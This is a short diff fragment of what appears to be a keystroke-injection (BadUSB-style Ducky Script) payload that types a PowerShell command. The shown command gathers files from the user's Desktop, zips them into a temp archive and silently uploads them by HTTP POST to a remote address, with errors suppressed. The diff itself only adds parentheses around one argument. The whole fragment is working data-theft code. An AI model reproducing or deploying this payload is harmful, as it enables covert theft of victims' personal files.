@@ -16,5 +16,5 @@ STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dsk.zip';Get-Chil
 STRING dItem
 STRING  "$env:USERPROFILE\Desktop" -Recurse -Force -EA 0|Where Length -lt 30MB|Compress-Archive -Dest
-STRING  $z -Force;if(Test-Path $z){UD $z}"
+STRING  $z -Force;if(Test-Path $z){UD ($z)}"
 ENTER
